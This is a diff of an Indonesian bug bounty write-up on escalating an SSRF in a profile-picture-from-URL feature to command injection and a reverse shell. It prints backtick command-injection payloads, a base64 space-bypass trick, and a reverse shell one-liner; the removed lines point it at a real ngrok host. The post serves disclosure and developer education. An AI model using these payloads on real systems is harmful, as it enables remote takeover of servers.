@@ -1,16 +1,16 @@
 ---
 title: '[BUG BOUNTY] Escalation SSRF to RCE'
 date: '2023-02-01T02:47:29+07:00'
-lastmod: '2023-03-02T20:33:23+07:00'
+lastmod: '2026-12-14T03:00:00+07:00'
 url: /escalation-ssrf-to-rce/
-author: Danang Avan M
+author: Danang Avan Maulana
 categories:
 - Bug Bounty
 tags:
 - Bug Bounty
 - RCE
 - SSRF
-description: Hallo bug hunterr ! Pada tulisan pertama saya di tahun 2023 kali ini saya ingin membahas bagaimana cara…
+description: 'Cerita bug bounty saat SSRF di fitur upload foto profil dari URL ternyata bisa dieskalasi menjadi command injection dan reverse shell dengan severity critical.'
 wp_id: 4444
 cover:
   image: Screenshot_3.png
@@ -20,44 +20,50 @@ authors:
 - dalpan
 ---
 
-Hallo bug hunterr ! Pada tulisan pertama saya di tahun 2023 kali ini saya ingin membahas bagaimana cara mendapatkan $1000 pertama ditahun ini dari sebuah kerentanan yang awalnya sebatas *informative*menjadi *critical severity*yaitu dengan meng-eskalasi kerentanan SSRF (yang kalo di Google kerentanan ini dianggap fitur) menjadi RCE yang dapat menghancurkan sebuah system.
+Halo, bug hunter! Di tulisan pertama saya tahun 2023 ini, saya ingin berbagi cara saya mendapat bounty $1000 pertama tahun ini dari kerentanan yang awalnya hanya *informative* lalu naik menjadi *critical*. Caranya dengan mengeskalasi SSRF, yang di beberapa program seperti Google pun sering dianggap fitur, menjadi *remote code execution* (RCE).
 
-**Case#1** Cerita saya mendapatkan bug SSRF tersebut.
+### Case #1: Menemukan SSRF
 
-Ketika melakukan Footprinting diberbagai menu yang ada, ada salah satu fitur yang menarik pehatian saya yaitu fitur “*Upload profile picture from URL*“.
+Saat *footprinting* berbagai menu, ada satu fitur yang menarik perhatian saya, yaitu “*Upload profile picture from URL*”.
 
-Tanpa berpikir panjang , langsung saya inputkan sebuah payload SSRF yang saya generate dari *Burpcollaborator*. dan resultnya pun payload tersebut ter-eksekusi dengan menampilkan sebuah *IP internal* dari server tersebut.
+Saya langsung memasukkan URL dari *Burp Collaborator*. Hasilnya, server target mengirim request ke Collaborator, dan alamat IP server ikut terlihat.
 
 ![](Screenshot_1.png)
 
-Namun, dengan itu semua belum cukup karena ini memanglah “*Fitur*” jelas saja payload saya ter-eksekusi. Jika saya report sekarang pun mungkin hasilnya hanya sebatas *Informative* seperti di Google.
+Tapi itu belum cukup. Fitur ini memang dirancang untuk mengambil gambar dari URL, jadi wajar jika server mengirim request ke luar. Jika saya laporkan saat itu, hasilnya kemungkinan besar hanya *informative*.
 
-**Case#2** Command Injection yang tak terduga
+### Case #2: Command injection yang tak terduga
 
-Setelah berpikir cukup lama dan membaca berbagai referensi mengenai bagaimana cara untuk meng-eskalasi serangan SSRF ini, saya baru teringat bahwa inputan URL tersebut tidak memiliki filter karakter apapun. (Modal sing penting yakin) Saya langsung membuat sebuah payload basic command injection seperti *id, whoami* dengan menambahkan fake params pada payload SSRF saya seperti ini :
+Setelah membaca berbagai referensi tentang cara mengeskalasi SSRF, saya teringat bahwa input URL itu sama sekali tidak memfilter karakter. Dugaan saya, URL tersebut diteruskan ke perintah shell (misalnya `curl` atau `wget`) di server. Dengan modal yakin, saya menyisipkan perintah sederhana seperti `id` dan `whoami` di dalam *backtick* pada parameter palsu di URL SSRF saya:
 
-Dan hasilnya, payload command injection saya ter-eksekusi, Terbaik emang !
+```
+https://collaborator/ssrf.png?id=`whoami`
+```
+
+Hasilnya, perintah tersebut tereksekusi dan output-nya ikut terkirim ke Collaborator.
 
 ![](SSRF-1.png)
 
-**Case#3** Bypass space untuk melakukan Reverse Shell
+### Case #3: Bypass spasi untuk reverse shell
 
-Aslinya untuk **case#2** saja sudah cukup untuk saya report, namun untuk lebih meyakinkan lagi bahwa itu memang benar-benar payload injection saya ter-eksekusi. saya melakukan riset kembali ketika beberapa command seperti cat /etc/passwd, /etc/hosts dll tidak tereksekusi yang membuat saya pesimis. apakah itu benar-benar sudah dilakukan eskalasi ke code injection.
+Sebenarnya Case #2 sudah cukup untuk dilaporkan. Tapi perintah yang mengandung spasi seperti `cat /etc/passwd` tidak tereksekusi, sehingga saya sempat ragu apakah ini benar-benar command injection. Kemungkinan besar spasi di URL memutus perintahnya, jadi saya perlu cara menjalankan perintah tanpa spasi.
 
-Mencoba melakukan backconnect / reverse shell menggunakan ngrok sebagai forwarder netcut sebagai listener.
-
-```
-sh -i >& /dev/tcp/3489-138-199-21-107.jp.ngrok.io/16844 0>&1
-```
-
-Final payload for Bypass space (base64) :
+Saya mencoba *reverse shell*, dengan ngrok sebagai *forwarder* dan netcat sebagai *listener*. Perintah yang ingin dijalankan:
 
 ```
-https://collaborator/ssrf.png?id=`{eval,$({echo,"c2ggLWkgPiYgL2Rldi90Y3AvMzQ4OS0xMzgtMTk5LTIxLTEwNy5qcC5uZ3Jvay5pby8xNjg0NCAwPiYx"}|{base64,-d})}`
+bash -i >& /dev/tcp/NGROK_HOST/NGROK_PORT 0>&1
+```
+
+Agar tidak ada spasi, perintah itu saya encode ke base64, lalu didecode dan dijalankan memakai *brace expansion* Bash (`{a,b}` dibaca sebagai `a b`):
+
+```
+https://collaborator/ssrf.png?id=`{echo,BASE64_PAYLOAD}|{base64,-d}|bash`
 ```
 
 ![](Screenshot_3.png)
 
-Dan benar saja reverse shell berhasil dilakukan terlihat seperti pada gambar diatas. tak perlu lebih jauh lagi saya langsung melaporkanya dan mendapatkan critical severity 😀
+Reverse shell berhasil, seperti terlihat pada gambar di atas. Saya tidak melangkah lebih jauh dan langsung melaporkannya. Hasilnya, laporan dinilai *critical* 😀
+
+Pelajaran untuk developer: jangan pernah meneruskan input pengguna ke perintah shell. Ambil URL dengan library HTTP bawaan bahasa pemrograman, validasi skema dan host-nya, lalu blokir akses ke alamat internal untuk mencegah SSRF.
 
 ![](SSRF-to-RCE.png)
